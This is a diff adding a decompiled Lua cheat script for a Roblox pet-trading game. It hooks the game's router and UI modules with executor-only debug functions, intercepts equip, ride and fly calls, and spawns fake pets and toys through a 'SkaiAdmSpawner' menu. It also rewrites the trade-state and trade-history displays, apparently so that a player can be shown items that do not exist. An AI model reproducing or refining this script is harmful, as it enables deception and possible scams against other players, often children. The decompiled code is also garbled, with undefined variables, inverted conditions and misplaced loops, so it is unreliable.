@@ -1,0 +1,1821 @@
+-- filename: 
+-- version: lua51
+-- line: [0, 0] id: 1
+local r2_1 = require(game.ReplicatedStorage.Fsys)
+r2_1 = r2_1.load("RouterClient")
+local r1_1 = debug.getupvalue(r2_1.init, 7)
+local r2_1, r3_1, r4_1 = pairs(r1_1)
+r6_1.Name = r5_1
+for r5_1, r6_1 in r2_1 do
+  r3_1 = game:GetService("ReplicatedStorage")
+  r2_1 = require(r3_1:WaitForChild("Fsys"))
+  r3_1 = r2_1.load("UIManager")
+  r4_1 = r2_1.load("ClientData")
+  r4_1 = r4_1.get("inventory")
+  local r6_1, r7_1, r8_1 = pairs(r4_1.toys)
+  if r10_1.id == "trade_license" then
+  end
+  for r9_1, r10_1 in r6_1 do
+    local r6_1 = function(r0_2, r1_2, ...)
+      -- line: [0, 0] id: 2
+      if r1_2 == upval_0 then
+        upval_1.set_app_visibility("TradeHistoryApp", true)
+      end
+      return upval_2["ToolAPI/Equip"]()
+      return 
+    end
+    local r7_1 = function(r0_4, r1_4)
+      -- line: [0, 0] id: 4
+      if r1_4 == upval_0 then
+        upval_1.set_app_visibility("TradeHistoryApp", false)
+      end
+      return upval_2["ToolAPI/Unequip"](r0_4, r1_4)
+      return 
+    end
+    r9_1 = require(game.ReplicatedStorage.Fsys)
+    r9_1 = r9_1.load("RouterClient")
+    local r14_1 = function(r0_6, r1_6, r2_6)
+      -- line: [0, 0] id: 6
+      if r1_6 ~= "ToolAPI/Equip" then
+        if r1_6 == "ToolAPI/Unequip" then
+        end
+        rawset(r0_6, r1_6, r2_6)
+      end
+      upval_0[r1_6] = r2_6
+      return
+    end
+    debug.setupvalue(r9_1.init)
+    r8_1 = game:GetService("Players")
+    r9_1 = game:GetService("ReplicatedStorage")
+    r10_1 = require(r9_1:WaitForChild("Fsys"))
+    local r11_1 = r10_1.load("UIManager")
+    if not r11_1.apps.TradeHistoryApp._ORIGINAL_create_trade_frame then
+      r11_1.apps.TradeHistoryApp._create_trade_frame = r11_1.apps.TradeHistoryApp._ORIGINAL_create_trade_frame
+    end
+    if not r11_1.apps.TradeApp._ORIGINAL_change_local_trade_state then
+      r11_1.apps.TradeApp._change_local_trade_state = r11_1.apps.TradeApp._ORIGINAL_change_local_trade_state
+    end
+    if not r11_1.apps.TradeApp._ORIGINAL_overwrite_local_trade_state then
+      r11_1.apps.TradeApp._overwrite_local_trade_state = r11_1.apps.TradeApp._ORIGINAL_overwrite_local_trade_state
+    end
+    r11_1.apps.TradeHistoryApp._ORIGINAL_create_trade_frame = r11_1.apps.TradeHistoryApp._create_trade_frame
+    r11_1.apps.TradeApp._ORIGINAL_change_local_trade_state = r11_1.apps.TradeApp._change_local_trade_state
+    r11_1.apps.TradeApp._ORIGINAL_overwrite_local_trade_state = r11_1.apps.TradeApp._overwrite_local_trade_state
+    local r16_1 = function(r0_8, r1_8, ...)
+      -- line: [0, 0] id: 8
+      local r3_8 = r0_8:_get_local_trade_state()
+      if not r3_8 then
+        if not r3_8.trade_id then
+          if r3_8.sender == upval_0 then
+            if not r1_8.sender_offer then
+              local r7_8 = table.clone(r1_8.sender_offer.items)
+              upval_1[r3_8.trade_id] = r6_8
+            end
+          end
+          if r3_8.recipient == upval_0 then
+            if not r1_8.recipient_offer then
+              r7_8 = table.clone(r1_8.recipient_offer.items)
+              upval_1[r3_8.trade_id] = r6_8
+            end
+          end
+        end
+      end
+      return upval_2._ORIGINAL_change_local_trade_state()
+      return 
+    end
+    r11_1.apps.TradeApp._change_local_trade_state = r16_1
+    local r16_1 = function(r0_89, r1_89, ...)
+      -- line: [0, 0] id: 89
+      if r1_89 then
+        if not upval_0._last_trade_id then
+          upval_1[upval_0._last_trade_id] = nil
+        end
+      end
+      return upval_0._ORIGINAL_overwrite_local_trade_state()
+      return 
+    end
+    r11_1.apps.TradeApp._overwrite_local_trade_state = r16_1
+    local r16_1 = function(r0_5, r1_5, ...)
+      -- line: [0, 0] id: 5
+      if not r1_5.trade_id then
+        if not upval_0[r1_5.trade_id] then
+          local r4_5 = table.clone(r1_5)
+          if not upval_0[r1_5.trade_id].isSender then
+            local r5_5 = table.clone(upval_0[r1_5.trade_id].items)
+            r4_5.sender_items = r5_5
+          end
+          r5_5 = table.clone(upval_0[r1_5.trade_id].items)
+          r4_5.recipient_items = r5_5
+          return r0_5._ORIGINAL_create_trade_frame()
+          return 
+        end
+      end
+      return r0_5._ORIGINAL_create_trade_frame()
+      return 
+    end
+    r11_1.apps.TradeHistoryApp._create_trade_frame = r16_1
+    r16_1 = game:GetService("ReplicatedStorage")
+    local r17_1 = game:GetService("Players")
+    local r18_1 = require(r16_1:WaitForChild("Fsys"))
+    local r19_1 = r18_1.load("UIManager")
+    local r23_1 = function(r0_87, r1_87, ...)
+      -- line: [0, 0] id: 87
+      if not r1_87 then
+        if r1_87.sender == upval_0.LocalPlayer then
+          if r1_87.sender_offer then
+          end
+          if r1_87.recipient == upval_0.LocalPlayer then
+          end
+        end
+        if not false then
+          if not upval_1 then
+            false.items = upval_1
+          end
+          upval_1 = nil
+        end
+      end
+      return upval_2()
+      return 
+    end
+    r19_1.apps.TradeApp._overwrite_local_trade_state = r23_1
+    local r24_1 = function(r0_7, r1_7, ...)
+      -- line: [0, 0] id: 7
+      if not upval_0.apps.TradeApp.local_trade_state then
+        if upval_0.apps.TradeApp.local_trade_state.sender == upval_1.LocalPlayer then
+          if "sender_offer" then
+          end
+          if upval_0.apps.TradeApp.local_trade_state.recipient == upval_1.LocalPlayer then
+          end
+        end
+        if not false then
+          if not r1_7[false] then
+            if not r1_7[false].items then
+              upval_2 = r1_7[false].items
+            end
+          end
+        end
+      end
+      return upval_3()
+      return 
+    end
+    r19_1.apps.TradeApp._change_local_trade_state = r24_1
+    r23_1 = game:GetService("TweenService")
+    r24_1 = game:GetService("Players")
+    local r26_1 = game:GetService("RunService")
+    local r29_1 = Color3.fromRGB(170, 0, 255)
+    local r30_1 = Color3.fromRGB(0, 255, 100)
+    local r31_1 = Color3.fromRGB(0, 200, 255)
+    local r30_1 = function()
+      -- line: [0, 0] id: 9
+      local r0_9 = require(game.ReplicatedStorage:WaitForChild("Fsys"))
+      set_thread_identity(2)
+      local r1_9 = r0_9.load("ClientData")
+      local r2_9 = r0_9.load("KindDB")
+      local r3_9 = r0_9.load("RouterClient")
+      local r4_9 = r0_9.load("DownloadClient")
+      local r5_9 = r0_9.load("AnimationManager")
+      local r6_9 = r0_9.load("new:PetRigs")
+      set_thread_identity(8)
+      local r12_9 = function(r0_70, r1_70)
+        -- line: [0, 0] id: 70
+        local r2_70 = upval_0.get(r0_70)
+        local r3_70 = table.clone(r2_70)
+        upval_0.predict(r0_70)
+        return
+      end
+      local r13_9 = function()
+        -- line: [0, 0] id: 82
+        local r0_82 = game:GetService("HttpService")
+        return r0_82:GenerateGUID(r0_82, false)
+        return 
+      end
+      local r14_9 = function(r0_24)
+        -- line: [0, 0] id: 24
+        if not upval_0[r0_24] then
+          return upval_0[r0_24]
+        end
+        local r1_24 = upval_1.promise_download_copy("Pets", r0_24)
+        r1_24 = r1_24:expect()
+        upval_0[r0_24] = r1_24
+        return r1_24
+      end
+      local r15_9 = function(r0_54, r1_54)
+        -- line: [0, 0] id: 54
+        local r2_54 = upval_0()
+        if upval_1[r0_54] then
+          warn("Pet ID not found: " .. r0_54)
+          return nil
+        end
+        set_thread_identity(2)
+        local r5_54 = math.random(1, 900000)
+        if r1_54 then
+        end
+        r5_54 = upval_2.get("inventory")
+        r5_54.pets[r2_54] = r4_54
+        set_thread_identity(8)
+        upval_3[r2_54] = r7_54
+        return r4_54
+      end
+      local r16_9 = function(r0_75)
+        -- line: [0, 0] id: 75
+        local r1_75 = upval_0()
+        if upval_1[r0_75] then
+          warn("Toy ID not found: " .. r0_75)
+          return nil
+        end
+        set_thread_identity(2)
+        local r4_75 = math.random(1, 900000)
+        r4_75 = upval_2.get("inventory")
+        r4_75.toys[r1_75] = r3_75
+        set_thread_identity(8)
+        return r3_75
+      end
+      local r17_9 = function(r0_81, r1_81)
+        -- line: [0, 0] id: 81
+        local r2_81 = r0_81:FindFirstChild("PetModel")
+        if r2_81 then
+          return
+        end
+        local r3_81, r4_81, r5_81 = pairs(r1_81.neon_parts)
+        local r8_81 = upval_0.get(r2_81)
+        r8_81 = r8_81.get_geo_part(r2_81, r6_81)
+        r8_81.Material = r7_81.Material
+        r8_81.Color = r7_81.Color
+        for r6_81, r7_81 in r3_81 do
+          return
+      end
+      local r18_9 = function(r0_33)
+        -- line: [0, 0] id: 33
+        local r3_33 = function(r0_34)
+          -- line: [0, 0] id: 34
+          upval_0.unique = #r0_34 + 1
+          upval_0.index = #r0_34 + 1
+          r0_34[#r0_34 + 1] = upval_0
+          return r0_34
+        end
+        upval_0("pet_char_wrappers", r3_33)
+        return
+      end
+      local r19_9 = function(r0_17)
+        -- line: [0, 0] id: 17
+        local r3_17 = function(r0_18)
+          -- line: [0, 0] id: 18
+          r0_18[#r0_18 + 1] = upval_0
+          return r0_18
+        end
+        upval_0("pet_state_managers", r3_17)
+        return
+      end
+      local r20_9 = function(r0_64, r1_64)
+        -- line: [0, 0] id: 64
+        local r2_64, r3_64, r4_64 = pairs(r0_64)
+        local r7_64 = r1_64(r6_64, r5_64)
+        if not r7_64 then
+          return r5_64
+        end
+        for r5_64, r6_64 in r2_64 do
+          return nil
+      end
+      local r21_9 = function(r0_58)
+        -- line: [0, 0] id: 58
+        local r3_58 = function(r0_59)
+          -- line: [0, 0] id: 59
+          local r3_59 = function(r0_60)
+            -- line: [0, 0] id: 60
+            if r0_60.pet_unique ~= upval_0 then
+              return false
+          end
+          local r1_59 = upval_0(r0_59, r3_59)
+          if r1_59 then
+            return r0_59
+          end
+          table.remove(r0_59, r1_59)
+          local r2_59, r3_59, r4_59 = pairs(r0_59)
+          r6_59.unique = r5_59
+          r6_59.index = r5_59
+          for r5_59, r6_59 in r2_59 do
+            return r0_59
+        end
+        upval_0("pet_char_wrappers", r3_58)
+        return
+      end
+      local r22_9 = function(r0_47)
+        -- line: [0, 0] id: 47
+        if upval_0[r0_47] then
+          return
+        end
+        if upval_0[r0_47].model then
+          return
+        end
+        local r4_47 = function(r0_48)
+          -- line: [0, 0] id: 48
+          local r3_48 = function(r0_49)
+            -- line: [0, 0] id: 49
+            if r0_49.char ~= upval_0.model then
+              return false
+          end
+          local r1_48 = upval_0(r0_48, r3_48)
+          if r1_48 then
+            return r0_48
+          end
+          local r2_48 = table.clone(r0_48)
+          r3_48 = table.clone(r2_48[r1_48])
+          r2_48[r1_48] = r3_48
+          r2_48[r1_48].states = r4_48
+          return r2_48
+        end
+        upval_1("pet_state_managers", r4_47)
+        return
+      end
+      local r23_9 = function(r0_41, r1_41)
+        -- line: [0, 0] id: 41
+        if upval_0[r0_41] then
+          return
+        end
+        if upval_0[r0_41].model then
+          return
+        end
+        local r5_41 = function(r0_42)
+          -- line: [0, 0] id: 42
+          local r3_42 = function(r0_43)
+            -- line: [0, 0] id: 43
+            if r0_43.char ~= upval_0.model then
+              return false
+          end
+          local r1_42 = upval_0(r0_42, r3_42)
+          if r1_42 then
+            return r0_42
+          end
+          local r2_42 = table.clone(r0_42)
+          r3_42 = table.clone(r2_42[r1_42])
+          r2_42[r1_42] = r3_42
+          r2_42[r1_42].states = r4_42
+          return r2_42
+        end
+        upval_1("pet_state_managers", r5_41)
+        return
+      end
+      local r24_9 = function(r0_28)
+        -- line: [0, 0] id: 28
+        if game.Players.LocalPlayer.Character then
+          return false
+        end
+        if game.Players.LocalPlayer.Character.PrimaryPart then
+          return false
+        end
+        local r2_28 = r0_28:FindFirstChild("RidePosition", true)
+        if r2_28 then
+          return false
+        end
+        local r3_28 = Instance.new("Attachment")
+        r3_28.Parent = r2_28
+        local r4_28 = Vector3.new(0, 1.237, 0)
+        r3_28.Position = r4_28
+        r3_28.Name = "SourceAttachment"
+        r4_28 = Instance.new("RigidConstraint")
+        r4_28.Name = "StateConnection"
+        r4_28.Attachment0 = r3_28
+        r4_28.Attachment1 = game.Players.LocalPlayer.Character.PrimaryPart.RootAttachment
+        r4_28.Parent = game.Players.LocalPlayer.Character
+        return true
+      end
+      local r25_9 = function()
+        -- line: [0, 0] id: 30
+        local r2_30 = function(r0_31)
+          -- line: [0, 0] id: 31
+          local r1_31 = table.clone(r0_31)
+          r1_31.states = r2_31
+          r1_31.is_sitting = false
+          return r1_31
+        end
+        upval_0("state_manager", r2_30)
+        return
+      end
+      local r26_9 = function(r0_37)
+        -- line: [0, 0] id: 37
+        local r3_37 = function(r0_38)
+          -- line: [0, 0] id: 38
+          local r1_38 = table.clone(r0_38)
+          r1_38.states = r2_38
+          r1_38.is_sitting = true
+          return r1_38
+        end
+        upval_0("state_manager", r3_37)
+        return
+      end
+      local r27_9 = function(r0_10)
+        -- line: [0, 0] id: 10
+        if upval_0[r0_10] then
+          return
+        end
+        if upval_0[r0_10].model then
+          return
+        end
+        local r4_10 = function(r0_11)
+          -- line: [0, 0] id: 11
+          local r3_11 = function(r0_12)
+            -- line: [0, 0] id: 12
+            if r0_12.char ~= upval_0.model then
+              return false
+          end
+          local r1_11 = upval_0(r0_11, r3_11)
+          if r1_11 then
+            return r0_11
+          end
+          table.remove(r0_11, r1_11)
+          return r0_11
+        end
+        upval_1("pet_state_managers", r4_10)
+        return
+      end
+      local r28_9 = function(r0_45)
+        -- line: [0, 0] id: 45
+        if upval_0[r0_45] then
+          return
+        end
+        if upval_0[r0_45].model then
+          return
+        end
+        if not upval_1 then
+          upval_1:Stop()
+          upval_1:Destroy()
+        end
+        local r2_45 = upval_0[r0_45].model:FindFirstChild("SourceAttachment", true)
+        if not r2_45 then
+          r2_45:Destroy()
+        end
+        if not game.Players.LocalPlayer.Character then
+          local r3_45, r4_45, r5_45 = pairs(game.Players.LocalPlayer.Character:GetDescendants())
+          local r8_45 = r7_45:IsA("BasePart")
+          if not r8_45 then
+            r8_45 = r7_45:GetAttribute("HaveMass")
+            if not r8_45 then
+              r7_45.Massless = false
+            end
+          end
+          for r6_45, r7_45 in r3_45 do
+          end
+          upval_2(r0_45)
+          upval_3()
+          upval_0[r0_45].model:ScaleTo(1)
+          upval_4 = nil
+          return
+      end
+      local r29_9 = function(r0_69, r1_69, r2_69)
+        -- line: [0, 0] id: 69
+        if upval_0[r0_69] then
+          return
+        end
+        if upval_0[r0_69].model then
+          return
+        end
+        if game.Players.LocalPlayer.Character then
+          return
+        end
+        if game.Players.LocalPlayer.Character.PrimaryPart then
+          return
+        end
+        upval_1 = r0_69
+        upval_2(r0_69, r2_69)
+        upval_3(r1_69)
+        upval_0[r0_69].model:ScaleTo(2)
+        upval_4(upval_0[r0_69].model)
+        local r5_69 = game.Players.LocalPlayer.Character.Humanoid.Animator:LoadAnimation(game.Players.LocalPlayer.Character.Humanoid.Animator)
+        upval_5 = r5_69
+        game.Players.LocalPlayer.Character.Humanoid.Sit = true
+        local r5_69, r6_69, r7_69 = pairs(game.Players.LocalPlayer.Character:GetDescendants())
+        local r10_69 = r9_69:IsA("BasePart")
+        if not r10_69 then
+          if r9_69.Massless == false then
+            r9_69.Massless = true
+            r9_69:SetAttribute("HaveMass", true)
+          end
+        end
+        for r8_69, r9_69 in r5_69 do
+          upval_5:Play()
+          return
+      end
+      local r30_9 = function(r0_86)
+        -- line: [0, 0] id: 86
+        upval_0(r0_86, "PlayerFlyingPet", "PetBeingFlown")
+        return
+      end
+      local r31_9 = function(r0_65)
+        -- line: [0, 0] id: 65
+        upval_0(r0_65, "PlayerRidingPet", "PetBeingRidden")
+        return
+      end
+      local r32_9 = function(r0_40)
+        -- line: [0, 0] id: 40
+        if upval_0[r0_40.unique] then
+          return
+        end
+        if upval_0[r0_40.unique].model then
+          return
+        end
+        upval_1(r0_40.unique)
+        upval_2(r0_40.unique)
+        upval_3(r0_40.unique)
+        upval_0[r0_40.unique].model:Destroy()
+        upval_0[r0_40.unique].model = nil
+        upval_4 = nil
+        return
+      end
+      local r33_9 = function(r0_74)
+        -- line: [0, 0] id: 74
+        if r0_74.category == "pets" then
+          if not upval_0 then
+            upval_1(upval_0)
+          end
+          local r1_74 = upval_2(r0_74.kind)
+          r1_74 = r1_74:Clone()
+          r1_74.Parent = workspace
+          upval_3[r0_74.unique].model = r1_74
+          if r0_74.properties.neon then
+            if not r0_74.properties.mega_neon then
+            end
+            upval_4(r1_74, upval_5[r0_74.kind])
+          end
+          upval_0 = r0_74
+          if r0_74.properties.rp_name then
+          end
+          local r5_74 = math.random(1, 900000)
+          r5_74 = math.random(0.01, 0.99)
+          upval_6({
+            char = r1_74,
+            mega_neon = r0_74.properties.mega_neon,
+            neon = r0_74.properties.neon,
+            player = game.Players.LocalPlayer,
+            entity_controller = game.Players.LocalPlayer,
+            controller = game.Players.LocalPlayer,
+            rp_name = "",
+            pet_trick_level = r0_74.properties.pet_trick_level,
+            pet_unique = r0_74.unique,
+            pet_id = r0_74.id,
+            location = r4_74,
+            pet_progression = r4_74,
+            are_colors_sealed = false,
+            is_pet = true,
+          })
+          upval_7({
+            char = r1_74,
+            player = game.Players.LocalPlayer,
+            store_key = "pet_state_managers",
+            is_sitting = false,
+            chars_connected_to_me = r4_74,
+            states = r4_74,
+          })
+        end
+        r1_74 = oldGet("ToolAPI/Equip")
+        return r1_74:InvokeServer(r1_74, r0_74.unique)
+        return
+      end
+      local r35_9 = function(r0_25)
+        -- line: [0, 0] id: 25
+        local r2_25 = function(r0_26, ...)
+          -- line: [0, 0] id: 26
+          return upval_0()
+          return 
+        end
+        return r1_25
+      end
+      local r36_9 = function(r0_67)
+        -- line: [0, 0] id: 67
+        local r2_67 = function(r0_68, ...)
+          -- line: [0, 0] id: 68
+          return upval_0()
+          return 
+        end
+        return r1_67
+      end
+      local r38_9 = function(r0_50, r1_50)
+        -- line: [0, 0] id: 50
+        if not upval_0[r0_50] then
+          upval_1(upval_0[r0_50].data)
+          return true, r4_50
+        end
+        local r3_50 = upval_2({action = "equip", is_server = true})
+        return r3_50:InvokeServer(r3_50, r0_50, r1_50)
+        return 
+      end
+      local r37_9 = r35_9(r38_9)
+      local r39_9 = function(r0_44)
+        -- line: [0, 0] id: 44
+        if not upval_0[r0_44] then
+          upval_1(upval_0[r0_44].data)
+          return true, r3_44
+        end
+        local r2_44 = upval_2({action = "unequip", is_server = true})
+        return r2_44:InvokeServer(r2_44, r0_44)
+        return 
+      end
+      r38_9 = r35_9(r39_9)
+      local r40_9 = function(r0_73)
+        -- line: [0, 0] id: 73
+        upval_0(r0_73.pet_unique)
+        return
+      end
+      r39_9 = r35_9(r40_9)
+      local r41_9 = function(r0_46)
+        -- line: [0, 0] id: 46
+        upval_0(r0_46.pet_unique)
+        return
+      end
+      r40_9 = r35_9(r41_9)
+      local r42_9 = function()
+        -- line: [0, 0] id: 35
+        upval_0(upval_1)
+        return
+      end
+      r41_9 = r35_9(r42_9)
+      local r43_9 = function()
+        -- line: [0, 0] id: 36
+        upval_0(upval_1)
+        return
+      end
+      r42_9 = r36_9(r43_9)
+      local r43_9 = function(r0_39)
+        -- line: [0, 0] id: 39
+        if r0_39 == "ToolAPI/Equip" then
+          return upval_0
+        end
+        if r0_39 == "ToolAPI/Unequip" then
+          return upval_1
+        end
+        if r0_39 == "AdoptAPI/RidePet" then
+          return upval_2
+        end
+        if r0_39 == "AdoptAPI/FlyPet" then
+          return upval_3
+        end
+        if r0_39 == "AdoptAPI/ExitSeatStatesYield" then
+          return upval_4
+        end
+        if r0_39 == "AdoptAPI/ExitSeatStates" then
+          return upval_5
+        end
+        return upval_6(r0_39)
+        return 
+      end
+      r3_9.get = r43_9
+      local r43_9, r44_9, r45_9 = pairs(r1_9.get("pet_char_wrappers"))
+      local r48_9 = r3_9.get("ToolAPI/Unequip")
+      r48_9:InvokeServer(r47_9.pet_unique)
+      for r46_9, r47_9 in r43_9 do
+        r43_9 = require(game.ReplicatedStorage.Fsys)
+        r44_9 = r43_9.load("InventoryDB")
+        local r45_9 = function(r0_71)
+          -- line: [0, 0] id: 71
+          local r1_71, r2_71, r3_71 = pairs(upval_0.pets)
+          local r6_71 = r5_71.name:lower()
+          local r7_71 = r0_71:lower()
+          if r6_71 == r7_71 then
+            return r5_71.id
+          end
+          for r4_71, r5_71 in r1_71 do
+            return false
+        end
+        GetPetByName = r45_9
+        local r45_9 = function(r0_72)
+          -- line: [0, 0] id: 72
+          local r1_72, r2_72, r3_72 = pairs(upval_0.toys)
+          local r6_72 = r5_72.name:lower()
+          local r7_72 = r0_72:lower()
+          if r6_72 == r7_72 then
+            return r5_72.id
+          end
+          for r4_72, r5_72 in r1_72 do
+            return false
+        end
+        GetToyByName = r45_9
+        r45_9 = Instance.new("ScreenGui")
+        r45_9.Name = "SkaiAdmSpawner"
+        r46_9 = upval_0:WaitForChild("PlayerGui")
+        r45_9.Parent = r46_9
+        r46_9 = Instance.new("Frame")
+        r47_9 = UDim2.new(0, 320, 0, 300)
+        r46_9.Size = r47_9
+        r47_9 = UDim2.new(0.5, -160, 0.4, -150)
+        r46_9.Position = r47_9
+        r47_9 = Color3.fromRGB(30, 30, 40)
+        r46_9.BackgroundColor3 = r47_9
+        r46_9.BackgroundTransparency = 1
+        r46_9.BorderSizePixel = 0
+        r46_9.ZIndex = 1
+        r46_9.Parent = r45_9
+        r47_9 = Instance.new("UICorner")
+        r48_9 = UDim.new(0, 10)
+        r47_9.CornerRadius = r48_9
+        r47_9.Parent = r46_9
+        r48_9 = Instance.new("UIStroke")
+        local r49_9 = Color3.fromRGB(170, 0, 255)
+        r48_9.Color = r49_9
+        r48_9.Thickness = 3
+        r48_9.Transparency = 0
+        r48_9.Parent = r46_9
+        r49_9 = Instance.new("Frame")
+        local r50_9 = UDim2.new(0, 330, 0, 310)
+        r49_9.Size = r50_9
+        r50_9 = Color3.new(0, 0, 0)
+        r49_9.BackgroundColor3 = r50_9
+        r49_9.BackgroundTransparency = 0
+        r49_9.BorderSizePixel = 0
+        r49_9.ZIndex = 0
+        r49_9.Parent = r45_9
+        r50_9 = Instance.new("UICorner")
+        local r51_9 = UDim.new(0, 15.5)
+        r50_9.CornerRadius = r51_9
+        r50_9.Parent = r49_9
+        r51_9 = r46_9:GetPropertyChangedSignal("Position")
+        local r53_9 = function()
+          -- line: [0, 0] id: 80
+          local r1_80 = UDim2.new(upval_1.Position.X.Scale, upval_1.Position.X.Offset - 5, upval_1.Position.Y.Scale, upval_1.Position.Y.Offset - 5)
+          upval_0.Position = r1_80
+          return
+        end
+        r51_9:Connect(r53_9)
+        r51_9 = UDim2.new(r46_9.Position.X.Scale, r46_9.Position.X.Offset - 5, r46_9.Position.Y.Scale, r46_9.Position.Y.Offset - 5)
+        r49_9.Position = r51_9
+        local r52_9 = Color3.fromRGB(170, 0, 255)
+        r53_9 = Color3.fromRGB(120, 0, 255)
+        local r54_9 = Color3.fromRGB(0, 100, 255)
+        local r55_9 = Color3.fromRGB(0, 200, 255)
+        local r56_9 = Color3.fromRGB(0, 255, 150)
+        local r57_9 = Color3.fromRGB(0, 255, 100)
+        local r58_9 = Color3.fromRGB(255, 100, 0)
+        local r54_9 = function()
+          -- line: [0, 0] id: 23
+          local r4_23 = upval_2:Create(Enum.EasingStyle.Linear, Enum.EasingDirection.Out)
+          local r1_23 = upval_2:Create(upval_2, upval_3, r4_23, {Color = upval_1[upval_0 % #upval_1 + 1]})
+          r1_23:Play()
+          upval_0 = upval_0 % #upval_1 + 1
+          wait(upval_4)
+          upval_5()
+          return
+        end
+        r55_9 = coroutine.wrap(r54_9)
+        r55_9()
+        r55_9 = Instance.new("TextLabel")
+        r56_9 = UDim2.new(1, 0, 0, 25)
+        r55_9.Size = r56_9
+        r55_9.BackgroundTransparency = 1
+        r55_9.Text = "m0_3a DC"
+        r55_9.Font = Enum.Font.FredokaOne
+        r55_9.TextSize = 20
+        r56_9 = Color3.fromRGB(240, 240, 255)
+        r55_9.TextColor3 = r56_9
+        r55_9.Parent = r46_9
+        r56_9 = Instance.new("Frame")
+        r57_9 = UDim2.new(1, 0, 0, 30)
+        r56_9.Size = r57_9
+        r56_9.BackgroundTransparency = 1
+        r56_9.Parent = r46_9
+        r57_9 = Instance.new("TextButton")
+        r58_9 = UDim2.new(0.5, 0, 1, 0)
+        r57_9.Size = r58_9
+        r58_9 = UDim2.new(0, 0, 0, 0)
+        r57_9.Position = r58_9
+        r57_9.Text = "Pets"
+        r58_9 = Color3.fromRGB(60, 60, 80)
+        r57_9.BackgroundColor3 = r58_9
+        r57_9.BackgroundTransparency = 0.1
+        r57_9.Font = Enum.Font.FredokaOne
+        r58_9 = Color3.fromRGB(255, 255, 255)
+        r57_9.TextColor3 = r58_9
+        r57_9.TextSize = 16
+        r57_9.Parent = r56_9
+        r58_9 = Instance.new("TextButton")
+        local r59_9 = UDim2.new(0.5, 0, 1, 0)
+        r58_9.Size = r59_9
+        r59_9 = UDim2.new(0.5, 0, 0, 0)
+        r58_9.Position = r59_9
+        r58_9.Text = "Toys"
+        r59_9 = Color3.fromRGB(60, 60, 80)
+        r58_9.BackgroundColor3 = r59_9
+        r58_9.BackgroundTransparency = 0.1
+        r58_9.Font = Enum.Font.FredokaOne
+        r59_9 = Color3.fromRGB(255, 255, 255)
+        r58_9.TextColor3 = r59_9
+        r58_9.TextSize = 16
+        r58_9.Parent = r56_9
+        r59_9 = Instance.new("UICorner")
+        local r60_9 = UDim.new(0, 6)
+        r59_9.CornerRadius = r60_9
+        r59_9.Parent = r57_9
+        r60_9 = r59_9:Clone()
+        r60_9.Parent = r58_9
+        r60_9 = Instance.new("UIStroke")
+        local r61_9 = Color3.fromRGB(255, 255, 255)
+        r60_9.Color = r61_9
+        r60_9.Thickness = 1.5
+        r60_9.Transparency = 0.1
+        r60_9.Parent = r57_9
+        r61_9 = r60_9:Clone()
+        r61_9.Parent = r58_9
+        r61_9 = Instance.new("UIStroke")
+        r61_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+        local r62_9 = Color3.new(0, 0, 0)
+        r61_9.Color = r62_9
+        r61_9.Thickness = 1.5
+        r61_9.Transparency = 0
+        r61_9.Parent = r57_9
+        r62_9 = r61_9:Clone()
+        r62_9.Parent = r58_9
+        r62_9 = Instance.new("Frame")
+        local r63_9 = UDim2.new(1, 0, 1, -55)
+        r62_9.Size = r63_9
+        r63_9 = UDim2.new(0, 0, 0, 55)
+        r62_9.Position = r63_9
+        r62_9.BackgroundTransparency = 1
+        r62_9.Visible = true
+        r62_9.Parent = r46_9
+        r63_9 = Instance.new("Frame")
+        local r64_9 = UDim2.new(1, 0, 1, -55)
+        r63_9.Size = r64_9
+        r64_9 = UDim2.new(0, 0, 0, 55)
+        r63_9.Position = r64_9
+        r63_9.BackgroundTransparency = 1
+        r63_9.Visible = false
+        r63_9.Parent = r46_9
+        local r66_9 = function()
+          -- line: [0, 0] id: 83
+          upval_0.Visible = true
+          upval_1.Visible = false
+          local r1_83 = Color3.fromRGB(80, 80, 100)
+          upval_2.BackgroundColor3 = r1_83
+          r1_83 = Color3.fromRGB(60, 60, 80)
+          upval_3.BackgroundColor3 = r1_83
+          return
+        end
+        r57_9.MouseButton1Click:Connect(r66_9)
+        local r66_9 = function()
+          -- line: [0, 0] id: 32
+          upval_0.Visible = false
+          upval_1.Visible = true
+          local r1_32 = Color3.fromRGB(60, 60, 80)
+          upval_2.BackgroundColor3 = r1_32
+          r1_32 = Color3.fromRGB(80, 80, 100)
+          upval_3.BackgroundColor3 = r1_32
+          return
+        end
+        r58_9.MouseButton1Click:Connect(r66_9)
+        r64_9 = Color3.fromRGB(80, 80, 100)
+        r57_9.BackgroundColor3 = r64_9
+        r64_9 = Color3.fromRGB(60, 60, 80)
+        r58_9.BackgroundColor3 = r64_9
+        r64_9 = Instance.new("TextBox")
+        local r65_9 = UDim2.new(0.85, 0, 0, 28)
+        r64_9.Size = r65_9
+        r65_9 = UDim2.new(0.075, 0, 0.1, 0)
+        r64_9.Position = r65_9
+        r65_9 = Color3.fromRGB(40, 40, 50)
+        r64_9.BackgroundColor3 = r65_9
+        r64_9.BackgroundTransparency = 0.2
+        r65_9 = Color3.fromRGB(255, 255, 255)
+        r64_9.TextColor3 = r65_9
+        r64_9.TextSize = 14
+        r64_9.Font = Enum.Font.FredokaOne
+        r64_9.PlaceholderText = "Enter Pet Name to Spawn"
+        r64_9.Text = ""
+        r64_9.ClearTextOnFocus = false
+        r64_9.Parent = r62_9
+        r65_9 = Instance.new("UICorner")
+        r66_9 = UDim.new(0, 6)
+        r65_9.CornerRadius = r66_9
+        r65_9.Parent = r64_9
+        r66_9 = Instance.new("UIStroke")
+        r66_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+        local r67_9 = Color3.new(0, 0, 0)
+        r66_9.Color = r67_9
+        r66_9.Thickness = 1.2
+        r66_9.Transparency = 0
+        r66_9.Parent = r64_9
+        r67_9 = Instance.new("UIStroke")
+        r67_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+        local r68_9 = Color3.fromRGB(255, 255, 255)
+        r67_9.Color = r68_9
+        r67_9.Thickness = 2.2
+        r67_9.Transparency = 0.25
+        r67_9.Parent = r64_9
+        local r70_9 = function()
+          -- line: [0, 0] id: 77
+          local r0_77 = require(game.ReplicatedStorage.Fsys)
+          r0_77 = r0_77.load("InventoryDB")
+          local r1_77, r2_77, r3_77 = pairs(r0_77)
+          if r4_77 == "pets" then
+            local r6_77, r7_77, r8_77 = pairs(r5_77)
+            upval_0[#upval_0 + 1] = r10_77.name
+            local r13_77 = r10_77.name:lower()
+            r13_77 = r13_77:gsub("%s+", "")
+            upval_1[#upval_1 + 1] = r13_77
+            for r9_77, r10_77 in r6_77 do
+            end
+            for r4_77, r5_77 in r1_77 do
